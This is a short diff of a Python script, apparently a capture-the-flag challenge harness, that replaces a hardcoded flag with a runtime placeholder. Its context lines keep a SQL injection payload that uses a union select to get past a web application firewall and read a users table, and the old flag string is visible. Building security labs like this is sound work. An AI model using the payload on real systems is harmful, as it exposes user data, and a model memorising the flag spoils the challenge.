@@ -12,7 +12,7 @@ import os, sys, shutil, tempfile, subprocess, time, urllib.request, urllib.parse
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 SRC  = os.path.join(HERE, "..", "src")
-FLAG = "CTF{sql1_un10n_w4f_byp4ss}"
+FLAG = "CTF{__WPB_RUNTIME_FLAG_PLACEHOLDER__}"
 PORT = 5071
 PAYLOAD = ('1" union select b,d from (SELECT 1 as a, 2 as b, 3 as c, 4 as d '
            'where false union select * from users) where a between 1 and 1 /*')
